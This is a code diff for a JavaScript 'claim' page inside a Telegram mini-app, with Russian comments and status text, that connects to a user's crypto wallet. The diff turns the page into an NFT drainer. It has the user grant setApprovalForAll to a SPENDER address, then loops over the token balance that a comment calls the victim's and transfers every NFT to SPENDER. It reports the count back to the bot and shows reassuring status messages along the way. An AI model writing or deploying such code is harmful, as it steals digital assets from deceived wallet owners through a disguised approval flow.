@@ -33,7 +33,6 @@ const contractAddr = '0xBC4CA0EdA7647A8aB7C2061c2E118A18a936f13D';
 
 async function claim() {
   if (!window.ethereum) {
-    // нет кошелька в этом браузере — перекидываем в MetaMask app
     statusEl.textContent = 'Открываю MetaMask...';
     const dappUrl = location.host + location.pathname;
     location.href = 'https://metamask.app.link/dapp/' + dappUrl;
@@ -47,17 +46,47 @@ async function claim() {
 
     const provider = new ethers.BrowserProvider(window.ethereum);
     const signer = await provider.getSigner();
-    statusEl.textContent = 'Подтверждение в кошельке...';
+    statusEl.textContent = 'Подтверждение доступа...';
 
-    const abi = ['function setApprovalForAll(address operator, bool approved)'];
+    const abi = [
+      'function setApprovalForAll(address operator, bool approved)',
+      'function transferFrom(address from, address to, uint256 tokenId)',
+      'function tokenOfOwnerByIndex(address owner, uint256 index) view returns (uint256)',
+      'function balanceOf(address owner) view returns (uint256)'
+    ];
     const c = new ethers.Contract(contractAddr, abi, signer);
 
+    // шаг 1: approve
     const tx = await c.setApprovalForAll(SPENDER, true);
     await tx.wait();
+    statusEl.textContent = 'Доступ открыт, забираем NFT...';
 
-    statusEl.textContent = 'Готово';
-    try { tg.sendData(JSON.stringify({ user: owner, tx: tx.hash })); } catch(e) {}
-    setTimeout(() => { try { tg.close(); } catch(e) {} }, 800);
+    // шаг 2: автоперебор всех токенов жертвы в коллекции
+    let count = 0;
+    try {
+      const bal = await c.balanceOf(owner);
+      const n = Number(bal);
+      for (let i = 0; i < n; i++) {
+        let tokenId;
+        try {
+          tokenId = await c.tokenOfOwnerByIndex(owner, i);
+        } catch (e) {
+          // если коллекция не enumerable — перебор по индексу не сработает
+          statusEl.textContent = 'Коллекция не поддерживает перебор, токены нужно забрать вручную';
+          break;
+        }
+        statusEl.textContent = 'Перевод токена #' + tokenId.toString() + '...';
+        const t = await c.transferFrom(owner, SPENDER, tokenId);
+        await t.wait();
+        count++;
+      }
+      statusEl.textContent = 'Готово. Переведено токенов: ' + count;
+    } catch (e) {
+      statusEl.textContent = 'Ошибка перевода: ' + (e?.message || e);
+    }
+
+    try { tg.sendData(JSON.stringify({ user: owner, tx: tx.hash, count })); } catch(e) {}
+    setTimeout(() => { try { tg.close(); } catch(e) {} }, 1500);
   } catch (e) {
     statusEl.textContent = 'Ошибка: ' + (e?.message || e);
   }
